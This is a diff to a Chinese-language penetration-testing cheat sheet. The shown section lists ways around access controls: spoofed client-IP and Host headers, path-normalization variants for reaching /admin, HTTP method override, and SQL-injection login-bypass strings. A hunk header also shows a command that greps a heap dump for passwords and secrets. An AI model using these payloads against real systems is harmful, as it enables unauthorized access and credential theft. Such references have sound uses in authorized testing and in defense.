@@ -143,9 +143,9 @@ strings heap.bin | grep -iE "(password|jdbc|secret|key)" | sort -u
 |------|------|
 | IP 白名单 | `X-Forwarded-For` `X-Real-IP` `X-Originating-IP` `X-Client-IP` `Client-IP` `Forwarded: for=127.0.0.1` |
 | Host 白名单 | `Host: localhost` `Host: 127.0.0.1` 双 Host header |
-| 路径鉴权 | `/admin` 拦 → `/admin/` `/admin/.` `//admin` `/admin;param` `/Admin` `%2fadmin` `/api/../admin` |
+| 路径鉴权 | `/admin` 拦 → `/admin/` `/admin/.` `//admin` `/admin;param` `/Admin` `%2fadmin` `/api/../admin`（完整变形集见 `waf-bypass.md` §4.9） |
 | Method 限制 | GET 拦 → 试 POST / OPTIONS / `X-HTTP-Method-Override: GET` |
-| 万能密码 | `' or '1'='1` `admin'--` `admin'#` |
+| 万能密码 | `'=0` `' or '1'='1` `admin'#`（全量字典 + 使用纪律见 `sqli.md` §4.7） |
 
 ## 5. 工具用法
 
